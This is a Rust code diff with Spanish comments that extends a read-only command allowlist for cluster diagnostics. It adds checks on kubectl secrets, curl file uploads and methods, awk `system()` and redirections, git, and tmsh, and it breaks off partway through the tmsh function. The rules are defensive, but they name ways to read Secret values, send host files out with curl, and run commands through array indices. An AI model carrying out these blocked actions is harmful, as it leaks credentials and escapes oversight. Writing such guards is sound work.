@@ -7,12 +7,18 @@
 //! contenedor) y ninguna redireccion escribe en un archivo. Aca esta lo que no se puede
 //! decidir con una regla de texto (`special`):
 //!
-//! - `oc` / `kubectl`: por verbo (`get`, `describe`, `logs`, `top`, `adm top`,
-//!   `rollout status|history`...), con cualquier opcion; nunca secrets ni el token.
-//! - `curl`: solo GET o HEAD (datos solo con `-G`), sin escribir archivos salvo /dev/null y
-//!   solo http(s). `wget`: solo `--spider` o a la salida.
+//! - `oc` / `kubectl`: por verbo (`get`, `describe`, `logs`, `top`, `adm top|node-logs`,
+//!   `rollout status|history`, `set env --list`...), con cualquier opcion. De un Secret, solo
+//!   nombres, tipos y claves (`-o name`, columnas o plantillas sin `.data`); nunca el token.
+//! - `curl`: solo GET o HEAD (datos solo con `-G`, o un POST a la API de consultas de
+//!   Prometheus), sin escribir archivos salvo /dev/null y solo http(s). `wget`: solo
+//!   `--spider` o a la salida.
 //! - `redis-cli`: por comando (`info`, `dbsize`, `slowlog len`, `ping`...).
 //! - `php -i`, `php-fpm -t`: solo esas opciones (con un archivo, `php` corre un script).
+//! - `awk`: un programa que no corre comandos (`system()`, `| getline`) ni escribe (`print >`).
+//! - `git`: los subcomandos que leen (`log`, `status`, `ls-remote`, `branch` sin crear...).
+//! - `tmsh` (F5): `list` y `show`, tambien en `-c "cd /; list ..."`.
+//! - `hostname`, `set`, `declare`/`export`, `unzip -l|-p`, `bash -n`: lo que no cambia nada.
 //! - La prueba de puerto `echo > /dev/tcp/HOST/PUERTO`: abre la conexion sin mandar nada.
 //!
 //! El resto va por la lista base de `policy::default_allowlist`. Es una heuristica: un GET a
@@ -70,8 +76,143 @@ pub fn special(c: &Simple) -> Option<Result<(), String>> {
         "wget" => wget(c),
         "redis-cli" => redis(c),
         _ if p == "php" || p.starts_with("php") && p[3..].chars().all(|ch| ch.is_ascii_digit() || ch == '.') || p.starts_with("php-fpm") => php(c),
+        "awk" | "gawk" | "mawk" | "nawk" => awk(c),
+        "git" => git(c),
+        "tmsh" => tmsh(c),
+        "hostname" => hostname(c),
+        "set" => set_builtin(c),
+        "declare" | "typeset" | "local" | "export" | "readonly" => declare(c),
+        "unzip" => unzip(c),
+        "mount" => mount(c),
+        // `python3 --version`: solo la version.
+        _ if p.strip_prefix("python").is_some_and(|v| v.chars().all(|ch| ch.is_ascii_digit() || ch == '.')) => {
+            if !c.args().is_empty() && c.args().iter().all(|a| matches!(a.text.as_str(), "--version" | "-V" | "-VV")) {
+                Ok(())
+            } else {
+                return None;
+            }
+        }
+        // Sin comando muestra el entorno (con uno es un envoltorio y el de adentro se revisa
+        // aparte). `env -S 'cmd'` corre `cmd`: no.
+        "env" => {
+            if c.args().iter().all(|a| matches!(a.text.as_str(), "-0" | "--null")) {
+                Ok(())
+            } else {
+                Err("`env` with these options can run a command".into())
+            }
+        }
+        // Guardan en una variable: con `a[$(cmd)]` como nombre, el indice corre `cmd`.
+        "read" => names_ok(c.args(), &["-a"], &["-d", "-n", "-N", "-p", "-t", "-u", "-i"], true),
+        "printf" if c.args().iter().any(|a| a.text == "-v") => names_ok(&c.args()[..2.min(c.args().len())], &["-v"], &[], false),
+        "wait" => names_ok(c.args(), &["-p"], &[], false),
+        "[" | "test" => {
+            let a = c.args();
+            match a.iter().position(|w| w.text == "-v").and_then(|i| a.get(i + 1)) {
+                Some(w) if w.dynamic || w.text.contains('[') => Err("`-v` with an array index runs what is inside it".into()),
+                _ => return None,
+            }
+        }
+        // `bash -n script`: revisa la sintaxis sin correr nada.
+        _ if SHELLS.contains(&p) && !c.wrapper => {
+            if shell_noexec(c.args()) {
+                Ok(())
+            } else {
+                return None;
+            }
+        }
         _ => return None,
     })
+}
+
+/// `bash -n script` (revisa la sintaxis) o `--version`: la `n` tiene que estar entre las
+/// opciones del principio y sin `-c` (`bash -c 'cmd' -n` corre `cmd`).
+fn shell_noexec(args: &[Word]) -> bool {
+    let mut found = false;
+    let mut i = 0;
+    while i < args.len() {
+        let t = args[i].text.as_str();
+        if t == "--version" || t == "--noexec" {
+            found = true;
+        } else if t == "--" || !t.starts_with('-') || t.len() < 2 {
+            break;
+        } else if t.starts_with("--") {
+            // --norc, --posix...
+        } else {
+            let f = &t[1..];
+            if f.contains('c') || f.contains('s') {
+                return false;
+            }
+            found |= f.contains('n');
+            if f.ends_with('o') || f.ends_with('O') {
+                i += 1;
+            }
+        }
+        i += 1;
+    }
+    found
+}
+
+/// Los nombres de variables de `read`, `printf -v`, `wait -p`: nombres fijos, sin indices.
+/// `name_opts` llevan un nombre; `value_opts`, otro valor. Con `rest`, lo que no es opcion
+/// tambien son nombres.
+fn names_ok(args: &[Word], name_opts: &[&str], value_opts: &[&str], rest: bool) -> Result<(), String> {
+    let plain = |w: &Word| !w.dynamic && w.text.chars().next().is_some_and(|c| c.is_ascii_alphabetic() || c == '_') && w.text.chars().all(|c| c.is_ascii_alphanumeric() || c == '_');
+    let bad = || Err("a variable name with an index or that is only known at run time can run commands".into());
+    let mut i = 0;
+    let mut opts = true;
+    while i < args.len() {
+        let w = &args[i];
+        let t = w.text.as_str();
+        if opts && t == "--" {
+            opts = false;
+        } else if opts && t.starts_with('-') && t.len() > 1 {
+            if name_opts.contains(&t) {
+                i += 1;
+                if !args.get(i).is_some_and(plain) {
+                    return bad();
+                }
+            } else if value_opts.contains(&t) {
+                i += 1;
+            } else if name_opts.iter().any(|n| t.starts_with(n)) && !plain(&Word { text: t[2..].into(), ..Default::default() }) {
+                return bad();
+            }
+        } else {
+            opts = false;
+            if rest && !plain(w) {
+                return bad();
+            }
+        }
+        i += 1;
+    }
+    Ok(())
+}
+
+/// El valor de una opcion (`-o x`, `-ox`, `--output=x`): el texto y si es dinamico.
+/// La ultima vez que aparece (es la que vale).
+fn opt_value(words: &[Word], names: &[&str]) -> Option<(String, bool)> {
+    let mut found = None;
+    let mut i = 0;
+    while i < words.len() {
+        let w = &words[i];
+        let t = w.text.as_str();
+        for n in names {
+            if t == *n {
+                found = Some(words.get(i + 1).map_or((String::new(), true), |v| (v.text.clone(), v.dynamic)));
+                i += 1;
+                break;
+            }
+            if let Some(v) = t.strip_prefix(&format!("{n}=")) {
+                found = Some((v.to_string(), w.dynamic));
+                break;
+            }
+            if n.len() == 2 && !n.starts_with("--") && t.starts_with(n) && t.len() > 2 && !t.starts_with("--") {
+                found = Some((t[2..].trim_start_matches('=').to_string(), w.dynamic));
+                break;
+            }
+        }
+        i += 1;
+    }
+    found
 }
 
 fn texts(args: &[Word]) -> Vec<&str> {
@@ -108,28 +249,71 @@ const KUBE_VALUE: &[&str] = &[
     "--tls-server-name", "-o", "--output", "-l", "--selector", "-c", "--container", "--field-selector", "--sort-by",
     "--since", "--since-time", "--tail", "--template", "-L", "--label-columns", "--chunk-size", "--limit-bytes",
     "--max-log-requests", "--revision", "-f", "--filename", "-k", "--kustomize", "--timeout", "--for", "-v", "--v",
-    "--loglevel", "--subresource", "--show-kind", "--api-group", "--resource", "--containers",
+    "--loglevel", "--subresource", "--api-group", "--resource", "--containers",
 ];
+
+/// Opciones de `get`/`describe` sin valor: con cualquier otra que no se conozca, no se sabe
+/// si la palabra que sigue es su valor o el tipo.
+const KUBE_BOOL: &[&str] = &[
+    "-A", "--all-namespaces", "--no-headers", "--show-labels", "--show-kind", "-w", "--watch", "--watch-only",
+    "--ignore-not-found", "-R", "--recursive", "--server-print", "--show-managed-fields", "--insecure-skip-tls-verify",
+    "--all", "--output-watch-events", "--show-events", "--warnings-as-errors", "--match-server-version",
+    "--disable-compression", "--export",
+];
+
+/// Como `positionals`, pero con las palabras (para saber cuales son dinamicas).
+fn positional_words<'a>(args: &'a [Word], with_value: &[&str]) -> Vec<&'a Word> {
+    let mut out = Vec::new();
+    let mut i = 0;
+    while i < args.len() {
+        let a = args[i].text.as_str();
+        if a == "--" {
+            out.extend(&args[i + 1..]);
+            break;
+        }
+        if a.starts_with('-') && a.len() > 1 {
+            if !a.contains('=') && with_value.contains(&a) {
+                i += 1;
+            }
+        } else {
+            out.push(&args[i]);
+        }
+        i += 1;
+    }
+    out
+}
 
 fn kube(c: &Simple) -> Result<(), String> {
     let p = c.program();
     let args = texts(c.args());
-    // Secrets: ni `get secret`, ni `describe secrets/x`, ni `get deploy,secret`.
-    if args.iter().any(|a| a.to_ascii_lowercase().contains("secret")) {
+    // `--raw /api/v1/namespaces/x/secrets/y`
+    if opt_value(c.args(), &["--raw"]).is_some_and(|(v, dynamic)| dynamic || v.to_ascii_lowercase().contains("secret")) {
         return Err(format!("`{p}` would show secrets"));
     }
     let has = |names: &[&str]| args.iter().any(|a| names.iter().any(|n| a == n || a.starts_with(&format!("{n}="))));
-    let pos = positionals(&args, KUBE_VALUE);
+    let posw = positional_words(c.args(), KUBE_VALUE);
+    let pos: Vec<&str> = posw.iter().map(|w| w.text.as_str()).collect();
     let verb = pos.first().copied().unwrap_or("");
     let sub = pos.get(1).copied().unwrap_or("");
     let ok = match verb {
-        "get" | "describe" | "logs" | "top" | "explain" | "api-resources" | "api-versions" | "version" | "events" | "status"
-        | "projects" | "wait" => true,
+        "get" | "describe" => {
+            secrets(c, verb, &posw[1..])?;
+            true
+        }
+        "logs" | "top" | "explain" | "api-resources" | "api-versions" | "version" | "events" | "status" | "projects" | "wait" => true,
         "cluster-info" => !has(&["--output-directory"]),
         "whoami" => !has(&["-t", "--show-token"]),
         "auth" => matches!(sub, "can-i" | "whoami"),
-        "adm" => sub == "top",
+        "adm" => matches!(sub, "top" | "node-logs"),
         "rollout" => matches!(sub, "status" | "history"),
+        // `set env RECURSO --list`: muestra las variables (sin `--resolve`, que trae los
+        // valores de los Secrets) y no cambia ninguna.
+        "set" => {
+            sub == "env"
+                && has(&["--list"])
+                && !has(&["--resolve", "-e", "--env", "--from", "--overwrite", "--keys", "--prefix"])
+                && pos[2..].iter().all(|a| !a.contains('=') && !a.ends_with('-'))
+        }
         "config" => matches!(sub, "view" | "current-context" | "get-contexts" | "get-clusters" | "get-users") && !has(&["--raw"]),
         // Sin nombre muestra el proyecto actual; con nombre lo cambia.
         "project" => pos.len() == 1,
@@ -143,6 +327,161 @@ fn kube(c: &Simple) -> Result<(), String> {
     } else {
         Err(format!("`{p} {}` can change something", [verb, sub].join(" ").trim()))
     }
+}
+
+/// Tipos que guardan secretos en sus datos (un OAuthClient tiene el suyo en `.secret`).
+fn secret_type(t: &str) -> bool {
+    let t = t.to_ascii_lowercase();
+    matches!(t.split('.').next().unwrap_or(""), "secret" | "secrets" | "oauthclient" | "oauthclients")
+}
+
+/// `get`/`describe` de Secrets (o de un tipo que recien se sabe al correr): solo pasa lo que
+/// muestra nombres, tipos y claves, no los valores.
+fn secrets(c: &Simple, verb: &str, res: &[&Word]) -> Result<(), String> {
+    let p = c.program();
+    let deny = || Err(format!("`{p}` would show secrets"));
+    let args = c.args();
+    // El tipo puede estar en cualquier palabra que no es una opcion (TIPO[,TIPO] NOMBRE,
+    // TIPO/NOMBRE, o tomada como valor de una opcion que no se conoce bien): se miran todas.
+    let secret = args.iter().filter(|a| !a.text.starts_with('-')).any(|w| w.text.split([',', '/', '=']).any(secret_type));
+    // Los tipos salen de un archivo (`-f`, `-k`) o de una variable.
+    let from_file = args.iter().any(|a| {
+        let t = a.text.as_str();
+        ["-f", "--filename", "-k", "--kustomize"].iter().any(|n| t == *n || t.starts_with(&format!("{n}=")))
+            || (t.starts_with("-f") && !t.starts_with("--"))
+    });
+    // Una opcion que no se conoce, con algo despues: puede correr las posiciones.
+    let odd = args.iter().enumerate().any(|(i, a)| {
+        let t = a.text.as_str();
+        let attached = !t.starts_with("--") && t.len() > 2;
+        t.starts_with('-') && t.len() > 1 && !t.contains('=') && !attached && !KUBE_VALUE.contains(&t) && !KUBE_BOOL.contains(&t)
+            && args.get(i + 1).is_some_and(|n| !n.text.starts_with('-'))
+    });
+    let typeish = |w: &Word| {
+        !w.dynamic && w.text.chars().next().is_some_and(|c| c.is_ascii_alphabetic()) && w.text.chars().all(|c| c.is_ascii_alphanumeric() || ".,/-_".contains(c))
+    };
+    let unknown = from_file
+        || res.first().is_some_and(|f| !typeish(f))
+        || (res.iter().any(|w| w.dynamic) && (odd || res.first().is_some_and(|f| f.text.contains('/'))));
+    if !secret && !unknown {
+        return Ok(());
+    }
+    if verb == "describe" {
+        return if secret { deny() } else { Ok(()) };
+    }
+    let Some((out, dynamic)) = opt_value(c.args(), &["-o", "--output"]) else {
+        // La tabla: nombre, tipo y cuantas claves.
+        return Ok(());
+    };
+    if dynamic {
+        return deny();
+    }
+    let (kind, inline) = match out.split_once('=') {
+        Some((k, v)) => (k.to_string(), Some(v.to_string())),
+        None => (out.clone(), None),
+    };
+    match kind.as_str() {
+        "wide" | "name" => Ok(()),
+        "jsonpath" | "jsonpath-as-json" | "go-template" | "template" | "custom-columns" => {
+            let t = match inline {
+                Some(t) => t,
+                None => match opt_value(c.args(), &["--template"]) {
+                    Some((t, false)) => t,
+                    _ => return deny(),
+                },
+            };
+            if t.is_empty() || reveals(&t) {
+                deny()
+            } else {
+                Ok(())
+            }
+        }
+        _ => deny(),
+    }
+}
+
+/// Una plantilla (jsonpath, go-template, custom-columns) que puede mostrar los datos de un
+/// Secret: `.data`, `.stringData`, el objeto entero (`.`, `{.items[*]}`), comodines.
+/// `range $k, $v := .data` con solo `$k` usado muestra las claves, no los valores.
+fn reveals(t: &str) -> bool {
+    let mut t = t.to_string();
+    while let Some((start, end, v)) = keys_range(&t) {
+        t.replace_range(start..end, "");
+        let used = t.match_indices(&v).any(|(i, _)| !t[i + v.len()..].starts_with(|c: char| c.is_ascii_alphanumeric() || c == '_'));
+        if used {
+            return true;
+        }
+    }
+    let lower = t.to_ascii_lowercase();
+    if ["..", "'data'", "\"data\"", "stringdata", "{@}", "last-applied", "'annotations'", "\"annotations\""].iter().any(|x| lower.contains(x)) {
+        return true;
+    }
+    // `$` solo es la raiz (el objeto entero); `$k` es una variable de un `range`.
+    let ch: Vec<char> = t.chars().collect();
+    if ch.iter().enumerate().any(|(i, c)| *c == '$' && !ch.get(i + 1).is_some_and(|n| n.is_ascii_alphanumeric() || *n == '_')) {
+        return true;
+    }
+    let ch: Vec<char> = t.chars().collect();
+    for k in 0..ch.len() {
+        if ch[k] != '.' {
+            continue;
+        }
+        let mut e = k + 1;
+        while e < ch.len() && (ch[e].is_ascii_alphanumeric() || ch[e] == '_' || ch[e] == '-') {
+            e += 1;
+        }
+        let seg: String = ch[k + 1..e].iter().collect();
+        // `.` solo (el objeto entero), `.*`, `.[...]`; las anotaciones (`last-applied-configuration`
+        // lleva los datos) y `.metadata` entera.
+        if seg.is_empty() || seg.eq_ignore_ascii_case("data") || seg.eq_ignore_ascii_case("annotations") {
+            return true;
+        }
+        if seg == "metadata" && ch.get(e) != Some(&'.') {
+            return true;
+        }
+        // `.items` o `.items[0]` impresos enteros, fuera de un `range`
+        if seg == "items" {
+            let mut f = e;
+            while f < ch.len() && ch[f] == '[' {
+                while f < ch.len() && ch[f] != ']' {
+                    f += 1;
+                }
+                f += 1;
+            }
+            let before: String = ch[..k].iter().collect();
+            if ch.get(f) != Some(&'.') && !before.trim_end().ends_with("range") {
+                return true;
+            }
+        }
+    }
+    false
+}
+
+/// `range $k, $v := .data` en `t`: donde empieza y termina, y el nombre del valor (`$v`).
+fn keys_range(t: &str) -> Option<(usize, usize, String)> {
+    let ident = |c: char| c.is_ascii_alphanumeric() || c == '_';
+    let mut from = 0;
+    while let Some(p) = t[from..].find("range") {
+        let st = from + p;
+        let found = (|| {
+            let r = t[st + 5..].trim_start().strip_prefix('$')?;
+            let kl = r.find(|c: char| !ident(c))?;
+            let r = r[kl..].trim_start().strip_prefix(',')?.trim_start().strip_prefix('$')?;
+            let vl = r.find(|c: char| !ident(c))?;
+            let v = format!("${}", &r[..vl]);
+            let r = r[vl..].trim_start().strip_prefix(":=")?.trim_start();
+            let r = r.strip_prefix(".data").or_else(|| r.strip_prefix(".stringData"))?;
+            if r.starts_with(|c: char| ident(c) || c == '.' || c == '[') {
+                return None;
+            }
+            Some((t.len() - r.len(), v))
+        })();
+        if let Some((end, v)) = found {
+            return Some((st, end, v));
+        }
+        from = st + 5;
+    }
+    None
 }
 
 // ----------------------------------------------------------------------------- curl
@@ -165,6 +504,8 @@ const CURL_LONG_VALUE: &[&str] = &[
 fn curl(c: &Simple) -> Result<(), String> {
     let args = texts(c.args());
     let (mut get, mut data) = (false, false);
+    let mut method: Option<String> = None;
+    let mut urls: Vec<&str> = Vec::new();
     let to_nowhere = |v: Option<&str>| matches!(v, Some("/dev/null") | Some("-"));
     let mut i = 0;
     while i < args.len() {
@@ -172,6 +513,7 @@ fn curl(c: &Simple) -> Result<(), String> {
         if a == "--" {
             for u in &args[i + 1..] {
                 url_ok(u)?;
+                urls.push(u);
             }
             break;
         }
@@ -188,14 +530,18 @@ fn curl(c: &Simple) -> Result<(), String> {
                 }
                 None => None,
             };
+            from_file(name, val)?;
             match name {
                 "get" => get = true,
                 "data" | "data-raw" | "data-binary" | "data-ascii" | "data-urlencode" => data = true,
-                "request" if !method_ok(val) => return Err(format!("`curl --request {}` is not a GET", val.unwrap_or(""))),
+                "request" => method = Some(val.unwrap_or("").to_string()),
                 "output" | "dump-header" | "trace" | "trace-ascii" | "stderr" if !to_nowhere(val) => {
                     return Err(format!("`curl --{name}` writes a file"));
                 }
-                "url" => url_ok(val.unwrap_or(""))?,
+                "url" => {
+                    url_ok(val.unwrap_or(""))?;
+                    urls.extend(val);
+                }
                 "json" | "form" | "form-string" | "upload-file" | "remote-name" | "remote-name-all" | "remote-header-name"
                 | "output-dir" | "config" | "cookie-jar" | "libcurl" | "hsts" | "alt-svc" | "etag-save" | "quote" | "next" => {
                     return Err(format!("`curl --{name}` sends data or writes a file"));
@@ -214,9 +560,18 @@ fn curl(c: &Simple) -> Result<(), String> {
                         Some(rest)
                     };
                     let v = val.as_deref();
+                    from_file(
+                        match ch {
+                            'd' => "data",
+                            'H' => "header",
+                            'b' => "cookie",
+                            _ => "",
+                        },
+                        v,
+                    )?;
                     match ch {
                         'd' => data = true,
-                        'X' if !method_ok(v) => return Err(format!("`curl -X {}` is not a GET", v.unwrap_or(""))),
+                        'X' => method = Some(v.unwrap_or("").to_string()),
                         'o' | 'D' if !to_nowhere(v) => return Err(format!("`curl -{ch}` writes a file")),
                         'F' | 'T' | 'K' | 'c' | 'Q' => return Err(format!("`curl -{ch}` sends data or writes a file")),
                         _ => {}
@@ -231,17 +586,51 @@ fn curl(c: &Simple) -> Result<(), String> {
             }
         } else {
             url_ok(a)?;
+            urls.push(a);
         }
         i += 1;
     }
-    if data && !get {
-        return Err("curl with data sends a POST (use -G to send it as a GET)".into());
+    let read_method = method.as_deref().is_none_or(|m| m.eq_ignore_ascii_case("GET") || m.eq_ignore_ascii_case("HEAD"));
+    if read_method && !(data && !get) {
+        return Ok(());
     }
-    Ok(())
+    // La API de consultas de Prometheus/Thanos toma la consulta por POST y solo lee.
+    let post = method.as_deref().is_none_or(|m| m.eq_ignore_ascii_case("POST"));
+    if post && !get && !urls.is_empty() && urls.iter().all(|u| prom_read(u)) {
+        return Ok(());
+    }
+    match method {
+        Some(m) if !read_method => Err(format!("`curl -X {m}` is not a GET")),
+        _ => Err("curl with data sends a POST (use -G to send it as a GET)".into()),
+    }
 }
 
-fn method_ok(m: Option<&str>) -> bool {
-    m.is_some_and(|m| m.eq_ignore_ascii_case("GET") || m.eq_ignore_ascii_case("HEAD"))
+/// `-d @archivo`, `--data-urlencode q@archivo`, `-H @archivo`, `-b archivo`: curl lee un
+/// archivo del host y lo manda (sin pasar por las reglas de rutas).
+fn from_file(name: &str, val: Option<&str>) -> Result<(), String> {
+    let v = val.unwrap_or("");
+    let reads = match name {
+        "data" | "data-binary" | "data-ascii" | "json" | "header" | "proxy-header" => v.starts_with('@'),
+        "data-urlencode" => v.split('=').next().is_some_and(|n| n.contains('@')),
+        "cookie" => !v.contains('='),
+        _ => false,
+    };
+    if reads {
+        Err(format!("`curl --{name}` reads a file and sends it"))
+    } else {
+        Ok(())
+    }
+}
+
+/// Una consulta a la API de Prometheus (o Thanos): `/api/v1/query`, `query_range`, `series`...
+fn prom_read(u: &str) -> bool {
+    let rest = u.split_once("://").map_or(u, |(_, r)| r);
+    let Some(p) = rest.find('/') else { return false };
+    let path = rest[p..].split(['?', '#']).next().unwrap_or("").trim_end_matches('/');
+    ["/api/v1/query", "/api/v1/query_range", "/api/v1/query_exemplars", "/api/v1/series", "/api/v1/labels", "/api/v1/format_query"]
+        .iter()
+        .any(|e| path.ends_with(e))
+        || (path.contains("/api/v1/label/") && path.ends_with("/values"))
 }
 
 /// Una direccion con esquema tiene que ser http o https (no file://, ftp://, smtp://...).
@@ -373,6 +762,389 @@ fn php(c: &Simple) -> Result<(), String> {
     }
 }
 
+// ----------------------------------------------------------------------------- awk
+
+fn awk(c: &Simple) -> Result<(), String> {
+    let p = c.program();
+    let args = c.args();
+    let mut progs: Vec<&Word> = Vec::new();
+    let mut sandbox = false;
+    let mut i = 0;
+    while i < args.len() {
+        let t = args[i].text.as_str();
+        if t == "--" {
+            if progs.is_empty() {
+                progs.extend(args.get(i + 1));
+            }
+            break;
+        }
+        if t.starts_with('-') && t.len() > 1 {
+            match t {
+                "-F" | "-v" | "--field-separator" | "--assign" => i += 1,
+                "-e" | "--source" => {
+                    i += 1;
+                    progs.extend(args.get(i));
+                }
+                "-S" | "--sandbox" => sandbox = true,
+                "--posix" | "--traditional" | "--compat" | "-c" | "-P" | "-r" | "--re-interval" | "-b" | "--characters-as-bytes"
+                | "-n" | "--non-decimal-data" | "-N" | "--use-lc-numeric" | "-M" | "--bignum" | "-s" | "--no-optimize" | "-O"
+                | "--optimize" => {}
+                _ if t.starts_with("-F") || t.starts_with("-v") || t.starts_with("--field-separator=") || t.starts_with("--assign=") => {}
+                _ if t.starts_with("--source=") => {}
+                // -f archivo, -i/-l (extensiones), -o/-p/-d (escriben archivos), -D, -W...
+                _ => return Err(format!("`{p} {t}`: cannot tell what it does")),
+            }
+        } else {
+            if progs.is_empty() {
+                progs.push(&args[i]);
+            }
+            break;
+        }
+        i += 1;
+    }
+    if sandbox {
+        return Ok(());
+    }
+    if progs.is_empty() {
+        return Err(format!("`{p}` without a program"));
+    }
+    for w in progs {
+        if w.dynamic {
+            return Err("the awk program comes from a variable".into());
+        }
+        awk_program(&w.text)?;
+    }
+    Ok(())
+}
+
+/// Un programa de awk que no corre comandos (`system()`, `cmd | getline`, `print | cmd`)
+/// ni escribe archivos (`print > f`). En awk, un `>` sin parentesis despues de `print` es
+/// una redireccion.
+fn awk_program(src: &str) -> Result<(), String> {
+    let s: Vec<char> = src.chars().collect();
+    let n = s.len();
+    let (mut in_print, mut paren, mut prev) = (false, 0i32, ' ');
+    let mut i = 0;
+    while i < n {
+        let c = s[i];
+        match c {
+            '"' => {
+                i += 1;
+                while i < n && s[i] != '"' {
+                    if s[i] == '\\' {
+                        i += 1;
+                    }
+                    i += 1;
+                }
+            }
+            '/' if !(prev.is_ascii_alphanumeric() || matches!(prev, '_' | ')' | ']' | '$' | '"')) && regex_end(&s, i).is_some() => {
+                // Una expresion regular: se saltea.
+                i = regex_end(&s, i).unwrap_or(n);
+            }
+            '#' => {
+                while i < n && s[i] != '\n' {
+                    i += 1;
+                }
+            }
+            '(' => paren += 1,
+            ')' => paren -= 1,
+            ';' | '\n' | '{' | '}' => in_print = false,
+            '>' if in_print && paren <= 0 => return Err("this awk program writes to a file".into()),
+            '|' if i + 1 < n && s[i + 1] == '|' => i += 1,
+            '|' => return Err("this awk program runs a command".into()),
+            '@' => return Err("this awk program loads code (`@load`, `@include`)".into()),
+            _ if c.is_ascii_alphabetic() || c == '_' => {
+                let st = i;
+                while i < n && (s[i].is_ascii_alphanumeric() || s[i] == '_') {
+                    i += 1;
+                }
+                let w: String = s[st..i].iter().collect();
+                match w.as_str() {
+                    "print" | "printf" => in_print = true,
+                    "system" => return Err("this awk program runs a command".into()),
+                    // Cambiar los archivos que lee el programa los saca de las reglas de rutas.
+                    "ARGV" | "ARGC" => return Err("this awk program changes the files it reads".into()),
+                    "getline" => {
+                        let mut j = i;
+                        while j < n && s[j] == ' ' {
+                            j += 1;
+                        }
+                        // `getline < "archivo"`, `getline linea < "archivo"`
+                        while j < n && (s[j].is_ascii_alphanumeric() || s[j] == '_') {
+                            j += 1;
+                        }
+                        while j < n && s[j] == ' ' {
+                            j += 1;
+                        }
+                        if s.get(j) == Some(&'<') {
+                            return Err("this awk program reads a file named inside it".into());
+                        }
+                    }
+                    _ => {}
+                }
+                prev = s[i - 1];
+                continue;
+            }
+            _ => {}
+        }
+        if !c.is_whitespace() {
+            prev = c;
+        }
+        i += 1;
+    }
+    Ok(())
+}
+
+/// Donde termina una expresion regular que empieza en `s[i]` (`/`). Si lo de adentro tiene
+/// lo unico con que awk corre o escribe algo (`system`, `getline`, `print`), se lee como
+/// codigo: `i++ / 2; system(...) / 1` es una division.
+fn regex_end(s: &[char], i: usize) -> Option<usize> {
+    let n = s.len();
+    let mut j = i + 1;
+    while j < n && s[j] != '/' {
+        if s[j] == '\\' {
+            j += 1;
+        } else if s[j] == '[' {
+            while j < n && s[j] != ']' {
+                j += 1;
+            }
+        } else if s[j] == '\n' {
+            return None;
+        }
+        j += 1;
+    }
+    if j >= n {
+        return None;
+    }
+    let body: String = s[i + 1..j].iter().collect();
+    if ["system", "getline", "print"].iter().any(|w| body.contains(w)) {
+        return None;
+    }
+    Some(j + 1)
+}
+
+// ----------------------------------------------------------------------------- git
+
+fn git(c: &Simple) -> Result<(), String> {
+    let args = texts(c.args());
+    let mut i = 0;
+    while i < args.len() {
+        let a = args[i];
+        match a {
+            "-C" | "--git-dir" | "--work-tree" | "--namespace" => i += 1,
+            "--no-pager" | "-P" | "--bare" | "--no-replace-objects" | "--literal-pathspecs" | "--no-optional-locks" => {}
+            _ if a.starts_with("--git-dir=") || a.starts_with("--work-tree=") || a.starts_with("--namespace=") => {}
+            // `-c core.pager=...`, `--exec-path`: hacen correr otro programa.
+            _ if a == "-c" || a.starts_with("--config-env") || a.starts_with("--exec-path") => {
+                return Err(format!("`git {a}` can run another program"));
+            }
+            _ if a.starts_with('-') => return Err(format!("`git {a}`: cannot tell what it does")),
+            _ => break,
+        }
+        i += 1;
+    }
+    let sub = args.get(i).copied().unwrap_or("");
+    let rest = &args[(i + 1).min(args.len())..];
+    if rest.iter().any(|a| a.starts_with("--output") || *a == "--ext-diff" || a.starts_with("--open-files-in-pager") || (sub == "grep" && a.starts_with("-O"))) {
+        return Err(format!("`git {sub}` with that option writes a file or runs a program"));
+    }
+    let flag = |f: &str| rest.iter().any(|a| *a == f || a.starts_with(&format!("{f}=")));
+    let pos: Vec<&str> = rest.iter().copied().filter(|a| !a.starts_with('-')).collect();
+    let ok = match sub {
+        "status" | "log" | "diff" | "show" | "ls-files" | "ls-tree" | "rev-parse" | "describe" | "blame" | "cat-file"
+        | "shortlog" | "rev-list" | "grep" | "show-ref" | "for-each-ref" | "count-objects" | "version" | "whatchanged"
+        | "name-rev" | "merge-base" | "check-ignore" => true,
+        "ls-remote" => !rest.iter().any(|a| *a == "-u" || a.starts_with("--upload-pack")),
+        // Listar sin crear, borrar ni renombrar.
+        "branch" => only_lists(rest, &["--list", "-l"], &["--contains", "--no-contains", "--merged", "--no-merged", "--points-at", "--sort", "--format"]),
+        "tag" => only_lists(rest, &["--list", "-l", "-n"], &["--contains", "--no-contains", "--merged", "--no-merged", "--points-at", "--sort", "--format"]),
+        "remote" => pos.is_empty() || matches!(pos[0], "show" | "get-url"),
+        "stash" => matches!(pos.first(), Some(&"list") | Some(&"show")),
+        "config" => {
+            ["--get", "--get-all", "--get-regexp", "--list", "-l", "--get-urlmatch"].iter().any(|f| flag(f))
+                && !["--add", "--unset", "--unset-all", "--replace-all", "--rename-section", "--remove-section", "-e", "--edit"].iter().any(|f| flag(f))
+        }
+        "reflog" => pos.first().is_none_or(|a| *a == "show"),
+        _ => false,
+    };
+    if ok {
+        Ok(())
+    } else {
+        Err(format!("`git {}` can change something", [sub, pos.first().copied().unwrap_or("")].join(" ").trim()))
+    }
+}
+
+/// `git branch`/`tag` que solo lista: opciones de listado, y nombres solo con `--list`.
+fn only_lists(rest: &[&str], list: &[&str], with_value: &[&str]) -> bool {
+    const LISTING: &[&str] = &[
+        "-a", "--all", "-r", "--remotes", "-v", "-vv", "--verbose", "--show-current", "--color", "--no-color", "--column",
+        "--no-column", "-i", "--ignore-case", "--abbrev", "--no-abbrev", "-q", "--quiet",
+    ];
+    let listing = rest.iter().any(|a| list.contains(a) || a.starts_with("-n"));
+    let mut i = 0;
+    while i < rest.len() {
+        let a = rest[i];
+        let name = a.split('=').next().unwrap_or(a);
+        if with_value.contains(&name) {
+            if !a.contains('=') {
+                i += 1;
+            }
+        } else if a.starts_with('-') {
+            if !(LISTING.contains(&name) || list.contains(&a) || a.starts_with("-n")) {
+                return false;
+            }
+        } else if !listing {
+            return false;
+        }
+        i += 1;
+    }
+    true
+}
+
+// ---------------------------------------------------------------------- tmsh (F5)
+
+/// `tmsh [-q] list|show ...` o `tmsh [-q] -c "cd /; list ...; show ..."`.
+fn tmsh(c: &Simple) -> Result<(), String> {
+    let args = c.args();
+    let mut script: Option<&Word> = None;
+    let mut rest: Vec<&str> = Vec::new();
+    let mut i = 0;
+    while i < args.len() {
+        match args[i].text.as_str() {
+            "-q" | "--quiet" => {}
+            "-c" => {
+                i += 1;
+                script = args.get(i);
+            }
+            a if a.starts_with('-') && rest.is_empty() => return Err(format!("`tmsh {a}`: cannot tell what it does")),
+            a => rest.push(a),
+        }
+        i += 1;
+    }
+    let cmds: Vec<String> = match script {
